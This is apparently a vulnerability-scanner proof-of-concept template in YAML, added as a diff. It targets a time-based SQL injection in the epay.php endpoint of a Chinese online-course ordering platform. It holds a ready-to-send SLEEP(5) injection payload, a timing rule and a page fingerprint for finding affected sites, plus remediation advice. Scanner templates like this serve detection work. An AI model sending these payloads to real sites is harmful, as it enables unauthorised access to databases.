@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0377
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /epay/epay.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: out_trade_no=' AND (SELECT 8078 FROM (SELECT(1))eEcA) AND 'aEmC'='aEmC
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /epay/epay.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: out_trade_no=' AND (SELECT 8078 FROM (SELECT(SLEEP(5)))eEcA) AND 'aEmC'='aEmC
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 6000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 29网课交单平台epay.php存在SQL注入漏洞
+    Description: |-
+      29网课交单平台 /epay/epay.php接口处存在SQL注入漏洞，未经授权攻击者可通过该漏洞获取数据库敏感信息，进一步利用可获取服务器权限，导致网站处于极度不安全状态。
+      【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+      目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：body="你在看什么呢？我写的代码好看吗"
+  en:
+    Name: 29 Online Course Order Submission Platform epay.php SQL Injection
+    Description: |-
+      A SQL injection vulnerability exists at the /epay/epay.php interface of the 29 online course order submission platform; an unauthorized attacker can obtain sensitive database information through this vulnerability, and further exploitation can lead to server privileges, leaving the website in an extremely insecure state.
+      [Judgment basis (timing baseline)] The second step carries a time-delay payload (`SLEEP(5)`); it is judged when the elapsed time ≥ the first-step baseline elapsed time + 6000ms. The measured elapsed time of **non-injected requests** within the same scan is used as the baseline, adapting to the target and the network (an absolute threshold would definitely produce false positives on slow networks).
+      Target-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target.
+    Solution: Use parameterized queries/prepared statements; validate input with type and whitelist checks; apply least privilege to database accounts; apply rate limiting and timeout control to the interface (to reduce the impact of heavy-load injection).
+    AffectedProducts: 'Fingerprint: body="你在看什么呢？我写的代码好看吗"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
